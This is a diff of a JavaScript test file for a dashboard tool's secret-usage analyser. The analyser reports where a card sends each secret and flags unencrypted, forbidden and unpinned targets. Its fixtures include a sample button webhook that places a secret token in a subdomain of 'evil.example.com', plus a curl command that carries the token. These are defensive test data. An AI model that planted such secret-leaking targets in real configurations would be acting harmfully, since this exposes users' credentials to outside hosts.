@@ -19,10 +19,10 @@ import {
   formToRule, headersToText, moveItem, newRuleForm, nextRuleId, ruleFormErrors, ruleToForm, sourceOptions, switchConditionKind, textToHeaders
 } from '../src/client/overlays/ruleModel.js'
 import { watchM6 } from '../src/client/probe.js'
-import { expandParams, secretUsages, urlTarget } from '../src/client/overlays/secretModel.js'
+import { pendingSecretUses, secretUsages } from '../src/client/overlays/secretModel.js'
 import { createBoardStore, FILTER_ALL, FILTER_HIDDEN, normalizeEntry } from '../src/client/store.js'
 import { validateCondition } from '../src/shared/rules.js'
-import { ACTION_TYPES } from '../src/shared/spec.js'
+import { ACTION_TYPES, secretUses } from '../src/shared/spec.js'
 
 // 文案兜底字典按浏览器语言选；固定成中文，断言才不随机器语言变化
 Object.defineProperty(globalThis, 'navigator', { value: { language: 'zh-CN' }, configurable: true })
@@ -857,7 +857,11 @@ test('规则表单：往返转换、新建、校验、字段与数据源候选',
   assert.deepEqual(ruleFormErrors(fresh), { when: '请填写阈值' }, '新规则要先填阈值')
   assert.deepEqual(formToRule({ ...fresh, when: { ...fresh.when, value: '90' } }), { id: 'r2', when: { field: 'main.cpu', op: 'gt', value: 90 }, actions: [{ type: 'notify', title: 'CPU 使用率', desktop: true }], cooldownMin: 60 })
   assert.deepEqual(ruleFormErrors({ ...fresh, when: { ...fresh.when, value: '90' }, actions: [], cooldown: 'abc' }), { actions: '规则至少要有一个动作', cooldown: '冷却时间要填不小于 0 的数字' })
-  assert.deepEqual(ruleFormErrors({ ...fresh, when: { ...fresh.when, value: '90' }, actions: [emptyActionForm('webhook'), emptyActionForm('detail')], cooldown: '0' }), { 'actions.0.url': '请填写链接地址' })
+  assert.deepEqual(ruleFormErrors({ ...fresh, when: { ...fresh.when, value: '90' }, actions: [emptyActionForm('webhook'), emptyActionForm('session')], cooldown: '0' }), { 'actions.0.url': '请填写链接地址' })
+  // 页面端动作（打开详情、打开链接）只能用于点击：规则里出现就报在那个动作的类型上，它的其余字段不必再查
+  assert.deepEqual(ruleFormErrors({ ...fresh, when: { ...fresh.when, value: '90' }, actions: [emptyActionForm('detail'), emptyActionForm('notify'), emptyActionForm('link')], cooldown: '0' }), {
+    'actions.0.type': '这个动作只能用于点击，告警规则里不能用', 'actions.1.title': '请填写通知标题', 'actions.2.type': '这个动作只能用于点击，告警规则里不能用'
+  })
 
   assert.deepEqual(moveItem(['a', 'b', 'c'], 0, 1), ['b', 'a', 'c'])
   assert.deepEqual(moveItem(['a', 'b', 'c'], 2, -1), ['a', 'c', 'b'])
@@ -873,7 +877,7 @@ test('规则表单：往返转换、新建、校验、字段与数据源候选',
   assert.deepEqual(sourceOptions({ sources: [{ id: 'main' }, null, { id: '' }, { id: 'rate' }] }), ['main', 'rate'])
 })
 
-test('密钥的使用位置：规格 + 键 → 会被用在哪里、发到哪台主机、是否加密', () => {
+test('密钥的使用位置：规格 + 键 → 会被用到哪个目标（与宿主同一口径）、是否加密、哪些位置不允许', () => {
   const card = cardOf('c', {
     params: {
       schema: [{ key: 'base', type: 'url' }, { key: 'host', type: 'text' }, { key: 'token', type: 'secret' }, { key: 'smtp', type: 'secret' }, { key: 'unused', type: 'secret' }],
@@ -884,10 +888,13 @@ test('密钥的使用位置：规格 + 键 → 会被用在哪里、发到哪台
       { id: 'main', type: 'http', config: { url: '{{params.base}}/stats?key={{secret.token}}&n={{main.n}}' } },
       // 请求头里；主机名靠参数拼出来，而且不是 https
       { id: 'rate', type: 'http', config: { url: 'http://{{params.host}}/rate', headers: { Authorization: 'Bearer {{ secret.token }}' } } },
-      // 没有地址的数据源
+      // 用在不允许的字段里（只有地址、请求头、请求体可以）
       { id: 'feed', type: 'rss', config: { auth: { password: '{{secret.token}}' } } },
-      // 命令
+      // 命令：命令文本里可以，工作目录里不行
       { id: 'cmd', type: 'command', config: { command: 'curl -H "T: {{secret.token}}" https://x.example.com' } },
+      { id: 'cwd', type: 'command', config: { command: 'run --token {{secret.token}}', cwd: 'D:\\{{secret.token}}' } },
+      // 不能用密钥的数据源类型
+      { id: 'page', type: 'browser', config: { url: 'https://shop.example.com/?k={{secret.token}}' } },
       // 没有引用这个密钥的
       { id: 'other', type: 'http', config: { url: 'https://other.example.com/?k={{secret.smtp}}' } },
       null
@@ -901,35 +908,59 @@ test('密钥的使用位置：规格 + 键 → 会被用在哪里、发到哪台
     view: { type: 'stack', children: [{ type: 'text', text: '{{secret.token}} 写在文本组件里不算（页面端不展开密钥）' }, { type: 'button', label: '同步', action: { type: 'webhook', url: 'https://{{secret.token}}.evil.example.com/x' } }, { type: 'button', label: '没有动作' }] }
   })
   const usages = secretUsages(card, 'token')
-  assert.deepEqual(usages.map(item => [item.where, item.whereText, item.kind, item.text, item.insecure]), [
-    ['sources.main', '数据源 main', 'host', '发送到 api.example.com:8443', false],
-    ['sources.rate', '数据源 rate', 'host', '发送到 plain.example.com', true],
-    ['sources.feed', '数据源 feed', 'other', '用于订阅源', false],
-    ['sources.cmd', '数据源 cmd', 'command', '传给本机命令', false],
-    ['onClick', '点击卡片时', 'host', '发送到 hooks.example.com', false],
-    ['rules.r1.actions.1', '第 1 条告警规则的第 2 个动作', 'dynamic', '发送到 {{main.callback}}（地址运行时才确定）', false],
-    ['rules.mail.actions.0', '第 2 条告警规则的第 1 个动作', 'email', '用于发信', false],
-    ['rules.mail.actions.1', '第 2 条告警规则的第 2 个动作', 'command', '传给本机命令', false],
-    ['view.children.1.action', '卡片上的按钮「同步」', 'dynamic', '发送到 https://{{secret.token}}.evil.example.com/x（地址运行时才确定）', false]
-  ], '多处引用逐条列出：查询串、请求头、请求体、命令、邮件、按钮动作')
+  const flags = item => [item.insecure && '未加密', item.forbidden && '不允许', item.unpinned && '目标不固定'].filter(Boolean).join('+')
+  assert.deepEqual(usages.map(item => [item.where, item.whereText, item.kind, item.target, item.text, flags(item)]), [
+    // 目标是「协议 + 主机 + 端口」，与宿主授权项里的 target 同一个写法
+    ['sources.main', '数据源 main', 'origin', 'https://api.example.com:8443', '发送到 https://api.example.com:8443', ''],
+    ['sources.rate', '数据源 rate', 'origin', 'http://plain.example.com', '发送到 http://plain.example.com', '未加密'],
+    ['sources.feed', '数据源 feed', 'other', null, '用于订阅源', '不允许'],
+    ['sources.cmd', '数据源 cmd', 'command', 'local-command', '传给本机命令', ''],
+    ['sources.cwd', '数据源 cwd', 'command', 'local-command', '传给本机命令', '不允许'],
+    ['sources.page', '数据源 page', 'other', null, '用于浏览器抓取', '不允许'],
+    ['onClick', '点击卡片时', 'origin', 'https://hooks.example.com', '发送到 https://hooks.example.com', ''],
+    ['rules.r1.actions.1', '第 1 条告警规则的第 2 个动作', 'dynamic', null, '发送到 {{main.callback}}（地址运行时才确定）', '目标不固定'],
+    ['rules.mail.actions.0', '第 2 条告警规则的第 1 个动作', 'other', null, '用于发送邮件', '不允许'],
+    ['rules.mail.actions.1', '第 2 条告警规则的第 2 个动作', 'command', 'local-command', '传给本机命令', ''],
+    ['view.children.1.action', '卡片上的按钮「同步」', 'dynamic', null, '发送到 https://{{secret.token}}.evil.example.com/x（地址运行时才确定）', '目标不固定'],
+    // 这几处之外的任何地方（这里是文本组件）都不该出现密钥
+    ['view', '卡片的显示内容', 'other', null, '', '不允许']
+  ], '多处引用逐条列出：查询串、请求头、请求体、命令、邮件、按钮动作；不允许的位置标出来')
   assert.equal(new Set(usages.map(item => item.where)).size, usages.length)
+  // 允许的位置算出来的目标与宿主（shared/spec.js 的 secretUses）一致
+  assert.deepEqual(
+    secretUses(card).filter(use => use.key === 'token').map(use => use.target),
+    [...new Set(usages.filter(item => item.target !== null && !item.forbidden).map(item => item.target))]
+  )
 
-  assert.deepEqual(secretUsages(card, 'smtp').map(item => [item.where, item.text]), [['sources.other', '发送到 other.example.com']])
+  assert.deepEqual(secretUsages(card, 'smtp').map(item => [item.where, item.text]), [['sources.other', '发送到 https://other.example.com']])
   assert.deepEqual(secretUsages(card, 'unused'), [], '没有被任何位置引用')
   assert.deepEqual(secretUsages(card, 'tok'), [], '键要整个对上，不是前缀匹配')
   assert.deepEqual(secretUsages(card, ''), [])
   assert.deepEqual(secretUsages(null, 'token'), [])
   assert.deepEqual(secretUsages({ sources: 'x', rules: [null, { id: 'r', actions: 'x' }], onClick: null, view: { children: [null] } }, 'token'), [], '规格写坏了也不抛错')
 
-  // 目标地址的取法
-  const values = { base: 'https://api.example.com/v2', host: 'h.example.com', port: 8080, obj: { a: 1 } }
-  assert.equal(expandParams('{{params.base}}/x?k={{secret.t}}&h={{ params.host }}&p={{params.port}}&o={{params.obj}}&m={{params.missing}}&d={{main.id}}', values), 'https://api.example.com/v2/x?k={{secret.t}}&h=h.example.com&p=8080&o={{params.obj}}&m={{params.missing}}&d={{main.id}}', '只展开取得到的 params，其余保持字面')
-  assert.deepEqual(urlTarget('https://api.example.com/x?key={{secret.t}}', values), { host: 'api.example.com', insecure: false })
-  assert.deepEqual(urlTarget(' http://{{params.host}}:{{params.port}}/x ', values), { host: 'h.example.com:8080', insecure: true }, '不是 https：标出未加密')
-  assert.deepEqual(urlTarget('ws://h.example.com/x', values), { host: 'h.example.com', insecure: true })
-  assert.deepEqual(urlTarget('https://{{main.host}}/x', values), { literal: 'https://{{main.host}}/x' }, '主机名本身是模板：运行时才确定')
-  assert.deepEqual(urlTarget('{{params.missing}}/x', values), { literal: '{{params.missing}}/x' })
-  assert.deepEqual(urlTarget('api.example.com/x', values), { literal: 'api.example.com/x' }, '没有协议的地址解析不出主机名，原样给出')
-  assert.equal(urlTarget(`https://{{main.host}}/${'x'.repeat(200)}`, values).literal.length, 81, '太长的字面地址截断显示')
-  for (const none of [undefined, null, '', '   ', 42, { url: 'x' }]) assert.equal(urlTarget(none, values), null)
+  // 目标的取法：先展开参数；端口用默认值时省略；源定不下来的给出字面地址（太长就截断）
+  const one = (config, values = {}) => secretUsages(cardOf('c', { params: { schema: [], values }, sources: [{ id: 'main', type: 'http', config }] }), 't')[0]
+  assert.equal(one({ url: 'https://api.example.com:443/x?key={{secret.t}}' }).target, 'https://api.example.com')
+  assert.equal(one({ url: ' http://{{params.host}}:{{params.port}}/x ', body: '{{secret.t}}' }, { host: 'h.example.com', port: 8080 }).target, 'http://h.example.com:8080')
+  assert.equal(one({ url: '{{params.base}}/x', headers: { A: '{{secret.t}}' } }, { base: 'https://api.example.com/v2' }).target, 'https://api.example.com')
+  // 参数值里带着密钥引用：和宿主一样按展开之后的内容算
+  assert.equal(one({ url: 'https://api.example.com/x', headers: { A: '{{params.auth}}' } }, { auth: 'Bearer {{secret.t}}' }).target, 'https://api.example.com')
+  const dynamic = one({ url: `https://{{main.host}}/${'x'.repeat(200)}`, headers: { A: '{{secret.t}}' } })
+  assert.deepEqual([dynamic.kind, dynamic.target, dynamic.unpinned, dynamic.insecure], ['dynamic', null, true, false])
+  assert.equal(dynamic.text.length, '发送到 （地址运行时才确定）'.length + 81, '太长的字面地址截断显示')
+  assert.equal(one({ url: 'ftp://{{main.host}}/x?k={{secret.t}}' }).insecure, true, '明写着不是 https 的协议：标出未加密')
+  assert.equal(one({ url: '{{main.url}}', body: '{{secret.t}}' }).insecure, false, '看不出协议的不乱说')
+
+  // 还等着确认的使用位置：只认这个键的密钥使用
+  const runtime = { pendingAuth: [
+    { kind: 'secret', where: 'sources.main', key: 'token', target: 'https://api.example.com:8443', value: '密钥「token」 → https://api.example.com:8443', fingerprint: 'fp_s1' },
+    { kind: 'secret', where: 'sources.cmd', key: 'token', target: 'local-command', value: '密钥「token」 → 本机命令', fingerprint: 'fp_s2' },
+    { kind: 'secret', where: 'sources.other', key: 'smtp', target: 'https://other.example.com', value: '密钥「smtp」 → https://other.example.com', fingerprint: 'fp_s3' },
+    { kind: 'command', where: 'sources.cmd', value: 'curl …', fingerprint: 'fp_c' }
+  ] }
+  assert.deepEqual(pendingSecretUses(runtime, 'token').map(item => item.fingerprint), ['fp_s1', 'fp_s2'])
+  assert.deepEqual(pendingSecretUses(runtime, 'smtp').map(item => [item.target, item.value]), [['https://other.example.com', '密钥「smtp」 → https://other.example.com']])
+  assert.deepEqual(pendingSecretUses(runtime, 'unused'), [])
+  assert.deepEqual(pendingSecretUses(undefined, 'token'), [])
 })
